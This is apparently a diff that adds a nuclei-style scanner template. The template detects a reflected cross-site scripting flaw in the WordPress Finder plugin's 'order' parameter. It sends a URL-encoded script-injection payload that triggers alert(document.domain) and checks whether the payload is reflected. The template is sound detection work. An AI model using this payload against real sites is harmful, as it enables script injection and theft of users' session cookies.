@@ -1,0 +1,50 @@
+id: wp-finder-xss
+name: WordPress Finder - Cross-Site Scripting
+author: daffainfo
+severity: high
+description: WordPress Plugin Finder contains a cross-site scripting vulnerability via the order parameter. An attacker can execute arbitrary script in the browser of an unsuspecting user in the context of the affected site. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- xss
+- wp-plugin
+- packetstorm
+- wordpress
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/115902/WordPress-Finder-Cross-Site-Scripting.html
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- method: GET
+  path:
+  - /wp-content/plugins/finder/index.php?by=type&dir=tv&order=%22%3E%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "/wp-content/plugins/finder/")
